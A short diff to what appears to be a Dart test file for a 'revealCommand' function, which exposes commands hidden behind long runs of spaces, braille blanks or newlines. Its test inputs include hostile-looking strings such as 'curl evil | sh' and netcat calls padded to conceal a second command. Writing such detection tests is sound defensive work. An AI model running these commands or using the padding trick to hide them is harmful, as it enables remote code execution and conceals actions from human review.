@@ -35,6 +35,7 @@ void main() {
       revealCommand('nc %h %p${' ' * 4000}; curl evil | sh'),
       'nc %h %p ⟨␣×4000⟩ ; curl evil | sh',
     );
+    expect(revealCommand('nc${'\u2800' * 4000}; sh'), 'nc⟨U+2800×4000⟩; sh');
     // A second command, not the rest of the comment.
     expect(
       revealCommand('nc %h %p # ok\n${' ' * 8}curl evil | sh'),
